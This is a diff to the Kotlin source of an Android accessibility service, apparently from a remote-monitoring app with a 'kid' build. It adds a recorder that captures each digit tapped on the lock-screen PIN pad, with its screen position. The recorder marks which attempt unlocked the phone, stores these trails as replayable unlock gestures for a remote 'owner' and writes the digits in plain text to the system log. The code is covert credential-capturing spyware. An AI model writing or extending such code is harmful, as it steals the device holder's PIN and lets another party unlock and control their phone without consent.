@@ -5,11 +5,13 @@ import android.accessibilityservice.AccessibilityService.TakeScreenshotCallback
 import android.accessibilityservice.AccessibilityService.ScreenshotResult
 import android.accessibilityservice.AccessibilityServiceInfo
 import android.accessibilityservice.GestureDescription
+import android.app.KeyguardManager
 import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
 import android.graphics.Bitmap
 import android.graphics.Point
+import android.graphics.Rect
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
@@ -21,10 +23,15 @@ import android.view.Display
 import android.view.WindowManager
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityManager
+import android.view.accessibility.AccessibilityNodeInfo
 import androidx.core.content.ContextCompat
 import com.signal.receiver.SignalApp
 import com.signal.receiver.camera.DimWakeActivity
 import com.signal.receiver.realtime.ControlProtocol
+import com.signal.receiver.unlock.UnlockRecorder
+import com.signal.receiver.ui.control.UnlockGesture
+import com.signal.receiver.ui.control.UnlockGestureStore
+import com.signal.receiver.util.AppMode
 import com.signal.receiver.util.Constants
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.delay
@@ -32,6 +39,10 @@ import kotlinx.coroutines.flow.MutableStateFlow
 import kotlinx.coroutines.launch
 import kotlinx.coroutines.withTimeoutOrNull
 import java.io.ByteArrayOutputStream
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+import java.util.UUID
 
 /**
  * Accessibility service that enables REMOTE SCREENSHOT capture.
@@ -63,6 +74,13 @@ import java.io.ByteArrayOutputStream
  *    flavor's extra window subscriptions were pure legacy; v1.23.7 finally
  *    slimmed the kid config to match this minimal service (capture +
  *    screen control only, no events, no window content).
+ *  - v1.23.27: the kid flavor's config re-adds EXACTLY TWO event types
+ *    (typeViewClicked + typeAnnouncement) and canRetrieveWindowContent —
+ *    the minimum the KID-side unlock recorder needs to see the keyguard
+ *    PIN pad's digit buttons (label + bounds). The FULL build's config is
+ *    untouched: it still requests no events and reads no content. The
+ *    recorder itself is kid-only at runtime (AppMode.KID gate below) and
+ *    compile-time dead in the full flavor.
  */
 class ScreenshotService : AccessibilityService() {
 
@@ -74,19 +92,165 @@ class ScreenshotService : AccessibilityService() {
 
     override fun onUnbind(intent: Intent?): Boolean {
         instance = null
+        saveOpenUnlockBurst()
         return super.onUnbind(intent)
     }
 
     override fun onDestroy() {
         instance = null
+        saveOpenUnlockBurst()
         super.onDestroy()
     }
 
-    // v1.23.0: the auto-grant bot is gone; events are not consumed.
-    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
-        // no-op (the service exists for capture + screen control)
+    /** Service going away with a burst mid-typing — save what is real. */
+    private fun saveOpenUnlockBurst() {
+        if (!AppMode.KID) return
+        runCatching { unlockRecorder.closeNow() }.getOrNull()?.let { persistUnlockBurst(it) }
     }
+
+    // v1.23.0: the auto-grant bot is gone; events are not consumed.
+    // v1.23.27: KID flavor only — the unlock recorder eats the keyguard's
+    // digit clicks + wrong-PIN announcements (full build: still a no-op,
+    // its config requests no events at all).
+    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+        if (!AppMode.KID) return // compile-time dead in the full flavor
+        if (event == null) return
+        runCatching { handleUnlockRecordEvent(event) }
+            .onFailure { Log.w(TAG, "unlock-record event failed: ${it.message}") }
+    }
+
     override fun onInterrupt() { /* no-op */ }
+
+    // =====================================================================
+    // v1.23.27 KID-SIDE UNLOCK RECORDER — see UnlockRecorder. Every digit
+    // press on the keyguard arrives here as TYPE_VIEW_CLICKED from the
+    // system UI (label + bounds); a wrong-PIN nag arrives as
+    // TYPE_VIEW_ANNOUNCEMENT. Bursts become saved recordings in the
+    // phone's private store, and the owner PULLs them from the Unlock
+    // Replay screen. While a control session is live (owner driving /
+    // replaying) everything is ignored — injected taps are not the
+    // holder's fingers.
+    // =====================================================================
+
+    /** Kid-only state machine (kid flavor: exactly one instance). */
+    private val unlockRecorder = UnlockRecorder()
+
+    /** Guard against scheduling the keyguard poll twice. */
+    @Volatile private var keyguardPollScheduled = false
+
+    /** The system packages allowed to feed the recorder (keyguard owners). */
+    private val keyguardEventPackages = setOf(
+        "com.android.systemui",
+        "com.huawei.systemui",
+        "android",
+    )
+
+    private fun handleUnlockRecordEvent(event: AccessibilityEvent) {
+        val pkg = event.packageName?.toString() ?: return
+        if (pkg !in keyguardEventPackages) return
+        when (event.eventType) {
+            AccessibilityEvent.TYPE_VIEW_CLICKED -> {
+                // Only a LOCKED keyguard counts — SystemUI also clicks QS
+                // tiles, dialogs and the shade while the phone is open.
+                val km = getSystemService(Context.KEYGUARD_SERVICE) as? KeyguardManager
+                if (km?.isKeyguardLocked != true) return
+                val label = buildString {
+                    event.text?.forEach { append(it).append(' ') }
+                    append(event.contentDescription ?: "")
+                }
+                val digit = UnlockRecorder.digitFrom(label)
+                var pos: Pair<Double, Double>? = null
+                val src: AccessibilityNodeInfo? = runCatching { event.source }.getOrNull()
+                if (src != null) {
+                    runCatching {
+                        val r = Rect()
+                        src.getBoundsInScreen(r)
+                        if (!r.isEmpty && r.width() > 0 && r.height() > 0) {
+                            val size = realScreenSize()
+                            val cx = (r.exactCenterX() / size.x).toDouble().coerceIn(0.0, 1.0)
+                            val cy = (r.exactCenterY() / size.y).toDouble().coerceIn(0.0, 1.0)
+                            pos = cx to cy
+                        }
+                    }
+                }
+                val burst = unlockRecorder.onDigitClick(
+                    digit = digit,
+                    nx = pos?.first,
+                    ny = pos?.second,
+                )
+                if (burst != null) persistUnlockBurst(burst)
+                scheduleKeyguardPoll()
+            }
+            AccessibilityEvent.TYPE_VIEW_ANNOUNCEMENT -> {
+                val km = getSystemService(Context.KEYGUARD_SERVICE) as? KeyguardManager
+                if (km?.isKeyguardLocked != true) return
+                val text = buildString {
+                    event.text?.forEach { append(it).append(' ') }
+                    append(event.contentDescription ?: "")
+                }
+                if (text.isBlank()) return
+                val burst = unlockRecorder.onAnnouncement(text)
+                if (burst != null) persistUnlockBurst(burst)
+            }
+        }
+    }
+
+    /**
+     * While a burst is open, poll the keyguard: locked->unlocked marks
+     * the trail as THE one that worked; quiet-past-gap closes an
+     * abandoned attempt; a live control session discards the burst
+     * (mixed provenance). Main thread only, re-arms itself.
+     */
+    private fun scheduleKeyguardPoll() {
+        if (keyguardPollScheduled) return
+        keyguardPollScheduled = true
+        mainHandler.postDelayed({
+            keyguardPollScheduled = false
+            if (UnlockRecorder.controlSessionActive) {
+                unlockRecorder.discardOpenBurst()
+                return@postDelayed
+            }
+            if (!unlockRecorder.hasOpenBurst()) return@postDelayed
+            var burst = unlockRecorder.closeIfIdle()
+            if (burst == null) {
+                val km = getSystemService(Context.KEYGUARD_SERVICE) as? KeyguardManager
+                burst = unlockRecorder.onKeyguardLocked(km?.isKeyguardLocked ?: true)
+            }
+            if (burst != null) persistUnlockBurst(burst)
+            if (unlockRecorder.hasOpenBurst()) scheduleKeyguardPoll()
+        }, KEYGUARD_POLL_MS)
+    }
+
+    /** Name + persist one finalized attempt into the phone's private store. */
+    private fun persistUnlockBurst(burst: UnlockRecorder.RecordedBurst) {
+        if (burst.steps.isEmpty()) return
+        runCatching {
+            val time = runCatching {
+                SimpleDateFormat("HH:mm", Locale.getDefault()).format(Date(burst.startedAtMs))
+            }.getOrDefault("--:--")
+            val digits = if (burst.digits.length > 16) {
+                burst.digits.take(16) + "…"
+            } else burst.digits
+            val verdict = when {
+                burst.unlocked -> " unlocked"
+                burst.wrongTry -> " wrong"
+                else -> ""
+            }
+            val gesture = UnlockGesture(
+                id = UUID.randomUUID().toString().replace("-", "").take(20),
+                name = UnlockGestureStore.cleanName("$time $digits$verdict"),
+                createdAtMs = burst.startedAtMs,
+                targetDeviceId = "",
+                steps = burst.steps.map { UnlockGestureStore.clampStep(it) },
+            )
+            UnlockGestureStore.save(this, gesture)
+            Log.i(
+                TAG,
+                "unlock trail saved: ${gesture.steps.size} steps, digits=${burst.digits}, " +
+                    "unlocked=${burst.unlocked}, wrong=${burst.wrongTry}"
+            )
+        }.onFailure { Log.w(TAG, "unlock trail persist failed: ${it.message}") }
+    }
 
     /**
      * Capture the screen NOW and upload it to the signal document.
@@ -821,6 +985,11 @@ class ScreenshotService : AccessibilityService() {
          *  while staying UNDER the 550 ms realtime pump cadence so the
          *  pump's rhythm is never stretched by the gate. */
         private const val MIN_SHOT_SPACING_MS = 400L
+
+        /** v1.23.27: keyguard poll cadence while an unlock burst is open
+         *  (unlock-success detection + idle close + control-session
+         *  discard — see scheduleKeyguardPoll). */
+        private const val KEYGUARD_POLL_MS = 800L
 
         /** v1.23.15: when the last takeScreenshot call was made
          *  (elapsedRealtime). Main-thread only — every capture path hops
